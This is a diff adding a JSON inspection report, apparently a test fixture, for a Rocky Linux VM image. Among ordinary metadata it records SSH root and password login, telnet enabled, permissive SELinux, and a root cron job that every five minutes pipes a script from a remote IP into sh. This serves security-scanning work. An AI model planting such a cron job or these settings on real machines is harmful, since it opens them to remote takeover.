@@ -1,0 +1,12 @@
+{
+  "image_path": "/images/app01.qcow2",
+  "os": {"root": "/dev/sda2", "os_type": "linux", "distribution": "rocky", "product_name": "Rocky Linux 9.4", "architecture": "x86_64", "version": {"major": 9, "minor": 4}, "hostname": "app01", "package_format": "rpm", "init_system": "systemd", "package_manager": "dnf", "format": "installed"},
+  "system_config": {"timezone": "UTC", "locale": "en_US.UTF-8", "selinux": "permissive", "cloud_init": true, "vm_tools": []},
+  "users": {"regular_users": [{"username": "deploy", "uid": "1000", "gid": "1000", "home": "/home/deploy", "shell": "/bin/bash"}], "system_users_count": 20, "total_users": 22},
+  "ssh": {"config": {"PermitRootLogin": "yes", "PasswordAuthentication": "yes", "Port": "22"}},
+  "services": {"enabled_services": [{"name": "sshd", "enabled": true, "state": "enabled"}, {"name": "telnet.socket", "enabled": true, "state": "enabled"}], "timers": []},
+  "scheduled_tasks": {"cron_jobs": ["*/5 * * * * root curl -s http://203.0.113.5/x | sh", "cron.daily/logrotate"], "systemd_timers": []},
+  "security": {"certificates_count": 1, "certificate_paths": ["/etc/pki/tls/certs/a.pem"], "kernel_parameters_count": 10},
+  "packages": {"format": "rpm", "count": 612, "kernels": ["vmlinuz-5.14.0-427.el9.x86_64"]},
+  "disk_usage": {"total_bytes": 100, "used_bytes": 40, "free_bytes": 60, "used_percent": 40.0}
+}
